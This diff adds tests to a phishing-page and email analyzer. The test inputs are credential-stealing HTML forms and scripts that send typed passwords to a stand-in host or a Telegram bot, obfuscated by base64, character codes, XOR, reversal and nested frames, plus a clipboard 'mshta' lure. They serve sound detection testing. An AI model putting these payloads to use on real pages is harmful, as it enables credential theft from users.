@@ -34,6 +34,123 @@ public sealed class HiddenContentTests
         Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.phish-test.sbs/p");
     }
 
+    private const string To = "https://collect.phish-test.sbs/p";
+    private const string Password = "<input type=password id=p>";
+
+    /// <summary>What browsers make a sign-in form of, or send away without one. Their rules are looser than any filter expects.</summary>
+    [Theory]
+    [InlineData("<FORM ACTION='" + To + "'><INPUT TYPE='PASSWORD'></FORM>")]
+    [InlineData("<form/action=" + To + "><input/type=password></form>")]
+    [InlineData("<form action='&#104&#116&#x74&#x70s://collect.phish-test.sbs/p'><input type='&#112;assword'></form>")]
+    [InlineData("<form action='ht\ttps://collect.phish\n-test.sbs/p'>" + Password + "</form>")]
+    [InlineData("<form action='https:\\\\collect.phish-test.sbs\\p'>" + Password + "</form>")]
+    [InlineData("<form action='https:/collect.phish-test.sbs/p'>" + Password + "</form>")]
+    [InlineData("<form action='//collect.phish-test.sbs/p'>" + Password + "</form>")]
+    [InlineData("<form>" + Password + "<button formaction='" + To + "'>Next</button></form>")]
+    [InlineData("<form action='#'>" + Password + "<input type=submit formaction='" + To + "'></form>")]
+    [InlineData("<form action='" + To + "'><input name=user_password style='-webkit-text-security:disc'></form>")]
+    [InlineData("<form action='" + To + "'><input type=text autocomplete='current-password'></form>")]
+    [InlineData("<form action='" + To + "'><input placeholder='Enter your password'></form>")]
+    [InlineData("<form action='mailto:a@phish-test.sbs'>" + Password + "</form>")]
+    [InlineData("<form id=f>" + Password + "</form><script>f.action = '" + To + "'</script>")]
+    [InlineData("<form id=f>" + Password + "</form><script>f.setAttribute('action', '" + To + "')</script>")]
+    [InlineData(Password + "<button onclick=\"fetch('" + To + "', { body: p.value })\">Next</button>")]
+    [InlineData(Password + "<script>var x = new XMLHttpRequest(); x.open('POST', '" + To + "'); x.send(p.value)</script>")]
+    [InlineData(Password + "<script>$.ajax({ type: 'POST', url: '" + To + "', data: p.value })</script>")]
+    [InlineData(Password + "<script>$.post('" + To + "', p.value)</script>")]
+    [InlineData(Password + "<script>new Image().src = '" + To + "?' + p.value</script>")]
+    [InlineData(Password + "<script>new WebSocket('wss://collect.phish-test.sbs/p').send(p.value)</script>")]
+    [InlineData(Password + "<script>fetch('https://api.telegram.org/bot1:a/sendMessage?text=' + p.value)</script>")]
+    [InlineData("<iframe srcdoc=\"<form action='" + To + "'>&lt;input type=password></form>\"></iframe>")]
+    public void SignInForm_IsFoundHoweverItIsWritten(string form)
+    {
+        var result = Analyze("a.html", $"<!doctype html><html><body>{form}</body></html>");
+
+        Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+        Assert.Contains("The page asks for a password.", result.Findings);
+        Assert.True(result.Reasons!.Count > 0);
+    }
+
+    /// <summary>A password field in a file is only harmless when nothing else can happen to what is entered.</summary>
+    [Theory]
+    [InlineData(Password + "<script src=app.js></script>", ThreatVerdict.Unknown)]
+    [InlineData(Password + "<button onclick='next()'>Next</button>", ThreatVerdict.Unknown)]
+    [InlineData("<form action='/login'>" + Password + "</form>", ThreatVerdict.Benign)]
+    [InlineData("<textarea id=t>&lt;form action=x&gt;</textarea><script>document.write(t.value)</script>", ThreatVerdict.Unknown)]
+    [InlineData("<textarea>&lt;form action=x&gt; is how a form begins.</textarea><script>var a = 1;</script>", ThreatVerdict.Benign)]
+    [InlineData("<input name=search placeholder='Search passwords'><script>fetch('https://api.garden.example/plants')</script>", ThreatVerdict.Benign)]
+    [InlineData("<script>var list = [3, 5, 8, 13, 21, 34, 55, 89, 144, 233, 377, 610, 987, 1597, 2584, 4181, 6765, 10946, 17711, 28657, 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13]; list.reverse();</script>", ThreatVerdict.Benign)]
+    [InlineData("<script>show('<form action=\"/login\">' + '<input type=\"password\">' + '</form>')</script>", ThreatVerdict.Unknown)]
+    public void OrdinaryPage_IsNotSuspicious(string content, ThreatVerdict verdict)
+    {
+        var result = Analyze("a.html", $"<!doctype html><html><body><p>Our garden opens in March. Bring gloves, seeds and good shoes, and ask for Ana at the gate.</p>{content}</body></html>");
+
+        Assert.True(result.Verdict == verdict, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
+        Assert.DoesNotContain(result.Findings, f => f.Contains(" hides ", StringComparison.Ordinal));
+    }
+
+    /// <summary>The scripts of a site talk to many others, which says nothing about its sign-in form. A chat does.</summary>
+    [Fact]
+    public void SiteWithScripts_IsNotJudgedLikeAFile()
+    {
+        static PageEvidence Inspect(string content) => PageInspector.Inspect($"<title>Garden</title>{Password}{content}", new Uri("https://garden.example/login"));
+
+        Assert.Equal((0, false), (Inspect($"<script>fetch('{To}')</script>").Score, Inspect("<script src=app.js></script>").Findings.Any(AnalysisGap.IsIn)));
+        Assert.Equal(40, Inspect("<script>fetch('https://api.telegram.org/bot1:a/sendMessage')</script>").Score);
+        Assert.Equal(60, PageInspector.Inspect("<iframe srcdoc=\"Press Win+R &lt;script&gt;navigator.clipboard.writeText('mshta x')&lt;/script&gt;\"></iframe>", new Uri("https://garden.example/")).Score);
+    }
+
+    public static TheoryData<string> PagesInAttributesAndNumbers => new()
+    {
+        $"<iframe src=\"data:text/html;base64,{B64(Form)}\"></iframe>",
+        $"<iframe srcdoc=\"&lt;script>document.write(atob('{B64(Form)}'))&lt;/script>\"></iframe>",
+        $"<img src=x onerror=\"{string.Concat($"document.write(atob('{B64(Form)}'))".Select(ch => $"&#{(int)ch};"))}\">",
+        $"<a href=\"{string.Concat($"javascript:document.write(atob('{B64(Form)}'))".Select(ch => $"&#{(int)ch};"))}\">Next</a>",
+        $"<script>document.write(String.fromCharCode({string.Join(",", Form.Select(ch => $"0x{(int)ch:x}"))}))</script>",
+        $"<script>document.write([{string.Join(",", Form.Select(ch => (int)ch))}].map(c => String.fromCharCode(c)).join(''))</script>",
+        $"<script>document.write([{string.Join(",", $"Hello {Form}".Select(ch => (int)ch))}].map(c => String.fromCharCode(c)).join(''))</script>",
+        $"<script>document.write([{string.Join(",", Form.Select(ch => ch + 7))}].map(c => String.fromCharCode(c - 7)).join(''))</script>",
+        $"<script>document.write([{string.Join(",", Form.Select(ch => ch ^ 42))}].map(c => String.fromCharCode(c ^ 42)).join(''))</script>",
+        $"<script>document.write(decode('{Convert.ToHexString(Encoding.ASCII.GetBytes(Form))}'))</script>",
+        $"<script>document.write('{string.Concat(Form.Select(ch => $"\\u{{{(int)ch:x}}}"))}')</script>",
+        $"<script>document.write('{string.Concat(Form.Select(ch => "\\" + Convert.ToString(ch, 8).PadLeft(3, '0')))}')</script>",
+        $"<script>document.write('{string.Concat(Form.Reverse())}'.split('').reverse().join(''))</script>",
+        $"<script>document.write(atob('{string.Concat(B64(Form).Reverse())}'.split('').reverse().join('')))</script>",
+        $"<script>document.write(atob(['{string.Join("', '", B64(Form).Chunk(9).Select(part => new string(part)))}'].join('')))</script>",
+        $"<script>document.write('{string.Join("' + '", Form.Chunk(3).Select(part => new string(part)))}')</script>"
+    };
+
+    [Theory]
+    [MemberData(nameof(PagesInAttributesAndNumbers))]
+    public void PageInAnAttributeOrInNumbers_IsFound(string content)
+    {
+        var result = Analyze("a.html", $"<!doctype html><html><body>{content}</body></html>");
+
+        Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
+        Assert.Contains(result.Findings, f => f.Contains("sends what is entered to another site, 'collect.phish-test.sbs'"));
+        Assert.Contains(result.CarvedIocs, i => i.Value == To);
+    }
+
+    /// <summary>A frame can hold a page that has a frame again. Each level doubles the signs for quotes and brackets.</summary>
+    [Fact]
+    public void PagesInPages_AreReadUpToALimit()
+    {
+        static string Frame(string page) => $"<iframe srcdoc=\"{page.Replace("&", "&amp;", StringComparison.Ordinal).Replace("\"", "&quot;", StringComparison.Ordinal)}\"></iframe>";
+        Assert.Contains(Analyze("a.html", $"<html>{Frame(Frame(Frame(Form)))}</html>").Findings, f => f.Contains("to another site"));
+        Assert.Contains(Analyze("a.html", $"<html>{string.Concat(Enumerable.Repeat(Frame("<p>x</p>"), 200))}{Frame(Form)}</html>").Findings, AnalysisGap.IsIn);
+    }
+
+    /// <summary>No genuine service asks for a password in the email itself.</summary>
+    [Fact]
+    public void EmailWithAPasswordField_IsSuspicious()
+    {
+        var result = Analyze("a.eml", $"From: a@b.example\r\nTo: c@d.example\r\nSubject: x\r\nMIME-Version: 1.0\r\nContent-Type: text/html\r\n\r\n<p>Hello</p>{Form}");
+
+        Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+        Assert.Contains(result.MatchedRules, r => r.RuleId == "NL-MAIL-010" && r.MatchedIndicators[0] == To);
+        Assert.Contains(AttackTechniqueMapper.Map([], [result]), t => t.Id == "T1598");
+    }
+
     [Theory]
     [InlineData("<html><script>location.href = \"https://collect.phish-test.sbs/login\";</script></html>")]
     [InlineData("<html><script>window.location.replace('https://collect.phish-test.sbs/login')</script></html>")]
@@ -259,18 +376,24 @@ public sealed class HiddenContentTests
         [
             new('A', 4_000_000), B64(new string('<', 3_000_000)), string.Concat(Enumerable.Repeat("%41", 1_300_000)), string.Concat(Enumerable.Repeat("\\x41'", 800_000)),
             string.Concat(Enumerable.Repeat("String.fromCharCode(1,2,3,4,5", 130_000)), $"\"{nested}\"", string.Concat(Enumerable.Repeat("location='", 1500)),
-            string.Concat(Enumerable.Repeat("<style>", 500_000)), string.Concat(Enumerable.Repeat("<a style='\\a \\\\'>", 200_000)), $"<img srcset='{new string(',', 3_900_000)}'>"
+            string.Concat(Enumerable.Repeat("<style>", 500_000)), string.Concat(Enumerable.Repeat("<a style='\\a \\\\'>", 200_000)), $"<img srcset='{new string(',', 3_900_000)}'>",
+            string.Concat(Enumerable.Repeat("'a'+", 950_000)), string.Concat(Enumerable.Repeat("['a',", 780_000)), string.Concat(Enumerable.Repeat("[\"[\",", 650_000)), string.Concat(Enumerable.Repeat("60,", 1_300_000)), string.Concat(Enumerable.Repeat("0x3c,", 780_000)),
+            $"{new string('3', 3_900_000)}.reverse()", $".reverse(){string.Concat(Enumerable.Repeat("'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", 118_000))}", string.Concat(Enumerable.Repeat("<iframe srcdoc=\"", 240_000)), string.Concat(Enumerable.Repeat("<textarea>&lt;", 280_000)), string.Concat(Enumerable.Repeat("&#1", 1_300_000)),
+            $"<iframe srcdoc='{string.Concat(Enumerable.Repeat("&amp;amp;amp;lt;iframe srcdoc=", 130_000))}'>", string.Concat(Enumerable.Repeat("<a onx='&'>", 350_000))
         ];
 
-        foreach (var file in files)
+        Assert.All(files.AsParallel().WithDegreeOfParallelism(4).Select(file =>
         {
             var started = Environment.TickCount64;
             var result = Analyze("a.html", $"<html><script>{file}</script></html>");
-            Assert.InRange(Environment.TickCount64 - started, 0, 10_000);
+            return (Start: file[..30], Milliseconds: Environment.TickCount64 - started, result.Findings);
+        }).ToList(), file =>
+        {
+            Assert.InRange(file.Milliseconds, 0, 10_000);
 
             // An error, such as a lack of memory, only ends the step it is in
-            Assert.DoesNotContain(result.Findings, f => f.Contains("Exception", StringComparison.Ordinal));
-        }
+            Assert.DoesNotContain(file.Findings, f => f.Contains("Exception", StringComparison.Ordinal));
+        });
     }
 
     private static StaticArtifactAnalysisResult Analyze(string name, string content) =>
